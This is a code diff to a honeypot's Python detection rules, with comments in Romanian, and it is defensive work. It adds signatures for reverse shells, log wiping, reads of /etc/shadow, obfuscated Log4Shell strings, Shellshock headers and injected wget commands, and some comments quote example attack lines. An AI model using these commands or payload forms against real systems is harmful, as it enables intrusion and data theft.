@@ -1,18 +1,23 @@
+import bisect
 import hashlib
 import ipaddress
 from collections import namedtuple
 from datetime import datetime, timedelta, timezone
-from urllib.parse import unquote
+from urllib.parse import unquote_plus
 
 from events import parse_time, content_id
 from scoring import score_to_severity
 from geo import geo_lookup
 from recommendations import recommend
 from attack_techniques import technique_for
-from texts import RULE_LABELS, REASON_TEMPLATES, COMMAND_TEMPLATE, HTTP_TEMPLATE, SECRET_LABELS, UNKNOWN
+from texts import (RULE_LABELS, REASON_TEMPLATES, COMMAND_TEMPLATE, HTTP_TEMPLATE,
+                   HTTP_FIELD_TEMPLATE, HTTP_FIELD_LABELS, SECRET_LABELS, UNKNOWN)
 
 # fiecare regula are PUNCTE, nu o severitate fixa. Punctele spun cat de grav e pasul
 # din lantul de atac. Severitatea iese la final din punctele adunate (vezi scoring.py).
+#
+# Se verifica TOATE regulile si ramane cea cu cele mai multe puncte (la egalitate, prima din tabel):
+# "chmod +x x; crontab c" e persistenta (45), nu doar "face un fisier executabil" (20).
 #
 # Fiecare regula are si un COD fix (ex. "reverse_shell"). Codul se salveaza; textul afisat
 # se face din cod abia la afisare (texts.py), ca sa-l putem schimba fara sa stricam datele.
@@ -26,19 +31,35 @@ TARGET_USERS = [
 ]
 
 # (text cautat oriunde in comanda, puncte, codul regulii)
+# Comanda e cautata cu litere mici si cu spatiile multiple facute unul ("bash  -i" -> "bash -i").
 COMMAND_PATTERNS = [
     ("/dev/tcp/", 50, "reverse_shell"),
+    ("/dev/udp/", 50, "reverse_shell"),
     ("bash -i", 50, "reverse_shell"),
     ("nc -e", 50, "reverse_shell"),
+    ("-e /bin/sh", 50, "reverse_shell"),           # nc 1.2.3.4 4444 -e /bin/sh
+    ("-e /bin/bash", 50, "reverse_shell"),
     ("authorized_keys", 45, "ssh_key_persistence"),
     ("/etc/shadow", 35, "read_shadow"),
     ("rm -rf /var/log", 30, "clear_logs"),
+    ("rm -fr /var/log", 30, "clear_logs"),
+    ("rm -f /var/log", 30, "clear_logs"),
+    ("/dev/null > /var/log", 30, "clear_logs"),    # cat /dev/null > /var/log/wtmp
+    ("/dev/null >/var/log", 30, "clear_logs"),
     ("base64 -d", 30, "decode_payload"),
+    ("base64 --decode", 30, "decode_payload"),
     ("python -c", 30, "python_exec"),
+    ("python3 -c", 30, "python_exec"),
     ("perl -e", 30, "perl_exec"),
     ("/etc/passwd", 25, "read_passwd"),
     ("history -c", 25, "clear_history"),
+    ("unset histfile", 25, "clear_history"),       # nu se mai scrie istoricul deloc
+    ("histfile=/dev/null", 25, "clear_history"),
     ("chmod +x", 20, "make_executable"),
+    ("chmod u+x", 20, "make_executable"),
+    ("chmod a+x", 20, "make_executable"),
+    ("chmod 777", 20, "make_executable"),
+    ("chmod 755", 20, "make_executable"),
     ("nohup", 20, "background_process"),
     ("\\x", 10, "shell_probe"),
 ]
@@ -50,22 +71,37 @@ COMMAND_WORDS = [
     ("curl", 30, "download_command"),
     ("tftp", 30, "download_command"),
     ("nc", 30, "netcat"),
+    ("ncat", 30, "netcat"),
     ("netcat", 30, "netcat"),
+    ("socat", 30, "netcat"),
     ("nmap", 25, "network_scan"),
+    ("masscan", 25, "network_scan"),
+    ("zmap", 25, "network_scan"),
     ("busybox", 8, "busybox_probe"),
     ("whoami", 6, "user_discovery"),
     ("id", 6, "user_discovery"),
     ("uname", 6, "system_discovery"),
 ]
 
-# (text cautat in adresa web decodata, puncte, codul regulii)
-HTTP_RULES = [
+# Log4Shell ascuns, cum il trimit scanerele reale: ${${lower:j}ndi:...}, ${${::-j}${::-n}${::-d}${::-i}:...},
+# ${jn${lower:d}i:...}. Log4j inlocuieste intai ${...} din interior, deci tot "jndi:" iese.
+LOG4SHELL = [
     ("${jndi:", 50, "web_log4shell"),
-    # comanda de descarcare injectata in adresa: /cgi-bin/;wget http://..., /shell?cd /tmp;wget ...
+    ("${${", 50, "web_log4shell"),
+    ("${::-", 50, "web_log4shell"),
+    ("${lower:", 50, "web_log4shell"),
+    ("${upper:", 50, "web_log4shell"),
+]
+
+# (text cautat in cererea web decodata, puncte, codul regulii): in adresa si in body-ul cererii
+HTTP_RULES = LOG4SHELL + [
+    # comanda de descarcare injectata: /cgi-bin/;wget http://..., /shell?cd /tmp;wget ...,
+    # sau in body (GPON, Huawei HG532: POST cu "dest_host=`wget http://...`")
     ("wget", 30, "web_command_injection"),
     ("curl", 30, "web_command_injection"),
     ("tftp", 30, "web_command_injection"),
     ("union select", 25, "web_sql_injection"),
+    ("union all select", 25, "web_sql_injection"),
     ("' or '", 25, "web_sql_injection"),
     ("or 1=1", 25, "web_sql_injection"),
     ("cmd=", 25, "web_command_injection"),
@@ -80,7 +116,29 @@ HTTP_RULES = [
     ("phpmyadmin", 6, "web_phpmyadmin_probe"),
     ("actuator", 6, "web_actuator_probe"),
 ]
-HTTP_RULE_CODES = {rule for _, _, rule in HTTP_RULES}
+
+# In User-Agent cautam doar exploit-urile trimise prin headere. Nu si "wget" / "curl":
+# "curl/8.5.0" sau "Wget/1.21" e numele uneltei care face cererea, nu o comanda injectata.
+HEADER_RULES = LOG4SHELL + [
+    ("() {", 50, "web_shellshock"),   # functie bash in header: () { :; }; /bin/sh -c ...
+]
+HTTP_RULE_CODES = {rule for _, _, rule in HTTP_RULES + HEADER_RULES}
+
+# unde cautam intr-o cerere web: (campul din payload_details, codul locului, regulile)
+# Locul "path" nu se salveaza in detaliile alertei (alertele vechi nu-l au); celelalte da.
+HTTP_FIELDS = [
+    ("http_path", "path", HTTP_RULES),
+    ("http_user_agent", "user_agent", HEADER_RULES),
+    ("raw_data", "body", HTTP_RULES),   # body-ul (max 4KB, fara parole); vezi request_line()
+]
+
+
+def request_line(payload):
+    """Linia unei cereri pe care serverul n-a putut-o citi ('GET /a;wget http://x HTTP/1.1', cu spatii
+    necodate): agentul n-are metoda si calea, pune toata linia in raw_data. Atunci raw_data e ruta."""
+    if text_of(payload, "http_method") or text_of(payload, "http_path"):
+        return ""
+    return text_of(payload, "raw_data")
 
 # puncte pentru lucruri care nu vin din tabele
 POINTS_DOWNLOAD = 40          # a descarcat ceva (are link in comanda)
@@ -140,11 +198,17 @@ def command_words(cmd):
     return words
 
 
+def same_spacing(text):
+    """Litere mici si un singur spatiu intre cuvinte: 'Bash  -i\\n' -> 'bash -i'"""
+    return " ".join(text.lower().split())
+
+
 def unquote_deep(text):
-    """Decodeaza adresa web de doua ori: '%252e' -> '%2e' -> '.'"""
-    once = unquote(text)
-    twice = unquote(once)
-    return twice.lower()
+    """Decodeaza cererea web de doua ori ('%252e' -> '%2e' -> '.'); '+' e spatiu ca in formulare:
+    '?id=1+union+select' -> '?id=1 union select'."""
+    once = unquote_plus(text)
+    twice = unquote_plus(once)
+    return same_spacing(twice)
 
 
 def honeytoken_files_read(command):
@@ -175,7 +239,7 @@ def stronger(first, second):
 
 
 class BruteForceTracker:
-    """Tine minte, pentru fiecare IP, la ce ore a gresit parola.
+    """Tine minte, pentru fiecare IP, la ce ore a gresit parola (sortate, de la veche la noua).
 
     Sta in RAM; la pornire se reface din login-urile din ultimele 10 minute (engine.py)."""
 
@@ -187,19 +251,23 @@ class BruteForceTracker:
         self.calls = 0
 
     def add_failure(self, ip, when):
-        """Noteaza o parola gresita. Intoarce cate a avut IP-ul in ultimele 10 minute."""
-        recent = []
-        for old in self.failures.get(ip, []):
-            if abs(when - old) <= self.window:
-                recent.append(old)
-        recent.append(when)
-        self.failures[ip] = recent
+        """Noteaza o parola gresita. Intoarce cate a avut IP-ul in cele 10 minute din jurul ei.
+
+        Orele stau sortate, deci numaratul e o cautare binara, nu o trecere prin toata lista:
+        un IP cu 50 de parole/s are 30.000 in fereastra (masurat: 5 ms -> cateva microsecunde
+        pe parola; inainte, 4 astfel de IP-uri ocupau tot procesorul containerului)."""
+        times = self.failures.setdefault(ip, [])
+        bisect.insort(times, when)
+        # uitam ce e mai vechi de 10 minute fata de cea mai noua greseala a IP-ului
+        too_old = bisect.bisect_left(times, times[-1] - self.window)
+        if too_old:
+            del times[:too_old]
 
         self.calls += 1
         if self.calls % 1000 == 0:
             self.forget_old(when)
 
-        return len(recent)
+        return bisect.bisect_right(times, when + self.window) - bisect.bisect_left(times, when - self.window)
 
     def should_report(self, ip, when):
         """True cel mult o data la 10 minute pentru acelasi IP."""
@@ -280,7 +348,7 @@ def describe(rule, details, event):
         "label": RULE_LABELS.get(rule, rule),
         "command": text_of(payload, "command").lower().strip(),
         "url": text_of(payload, "extracted_url"),
-        "path": text_of(payload, "http_path"),
+        "path": text_of(payload, "http_path") or request_line(payload),
         "user": text_of(creds, "username").strip().lower(),
         "password": text_of(creds, "password"),
         "port": event.get("target_port", "?"),
@@ -288,13 +356,15 @@ def describe(rule, details, event):
     fields.update(details)
     if "secret" in details:
         fields["secret"] = SECRET_LABELS.get(details["secret"], details["secret"])
+    if "field" in details:
+        fields["field"] = HTTP_FIELD_LABELS.get(details["field"], details["field"])
     if rule == "file_download" and fields["url"] == "":
         fields["url"] = UNKNOWN
 
     if rule in REASON_TEMPLATES:
         template = REASON_TEMPLATES[rule]
     elif rule in HTTP_RULE_CODES:
-        template = HTTP_TEMPLATE
+        template = HTTP_FIELD_TEMPLATE if "field" in details else HTTP_TEMPLATE
     else:
         template = COMMAND_TEMPLATE
     return template.format_map(fields)
@@ -320,7 +390,7 @@ def alert_view(alert, event=None):
 
 def check_command(event):
     payload = event.get("payload_details") or {}
-    cmd = text_of(payload, "command").lower().strip()
+    cmd = same_spacing(text_of(payload, "command"))
     url = text_of(payload, "extracted_url")
     # citirea unui fisier-momeala nu se pierde in spatele unei reguli mai slabe (uname, id),
     # dar nici nu acopera una mai grava (cat chap-secrets | nc ... ramane netcat)
@@ -335,19 +405,21 @@ def check_honeytoken_read(cmd):
 
 
 def command_rules(cmd, url):
+    """Toate regulile pentru comenzi; ramane cea mai grava. Un link (40) nu ascunde un reverse shell (50)."""
+    verdict = NOT_A_THREAT
     if url:
-        return Verdict(True, POINTS_DOWNLOAD, "download_attempt", {})
+        verdict = Verdict(True, POINTS_DOWNLOAD, "download_attempt", {})
 
     for text, points, rule in COMMAND_PATTERNS:
         if text in cmd:
-            return Verdict(True, points, rule, {"match": text})
+            verdict = stronger(verdict, Verdict(True, points, rule, {"match": text}))
 
     words = command_words(cmd)
     for word, points, rule in COMMAND_WORDS:
         if word in words:
-            return Verdict(True, points, rule, {"match": word})
+            verdict = stronger(verdict, Verdict(True, points, rule, {"match": word}))
 
-    return NOT_A_THREAT
+    return verdict
 
 
 def check_login(event, tracker):
@@ -387,14 +459,21 @@ def check_login(event, tracker):
 
 
 def check_http(event):
+    """Adresa, User-Agent-ul si body-ul cererii; ramane regula cea mai grava (la egalitate, adresa)."""
     payload = event.get("payload_details") or {}
-    decoded = unquote_deep(text_of(payload, "http_path"))
-
-    for text, points, rule in HTTP_RULES:
-        if text in decoded:
-            return Verdict(True, points, rule, {"match": text})
-
-    return NOT_A_THREAT
+    broken = request_line(payload) != ""
+    verdict = NOT_A_THREAT
+    for field, where, rules in HTTP_FIELDS:
+        decoded = unquote_deep(text_of(payload, field))
+        if decoded == "":
+            continue
+        if broken and field == "raw_data":
+            where = "path"   # linia cererii stricate e ruta, nu body: "... pe ruta: GET /a;wget ..."
+        for text, points, rule in rules:
+            if text in decoded:
+                details = {"match": text} if where == "path" else {"match": text, "field": where}
+                verdict = stronger(verdict, Verdict(True, points, rule, details))
+    return verdict
 
 
 def check_event(event, tracker=None):
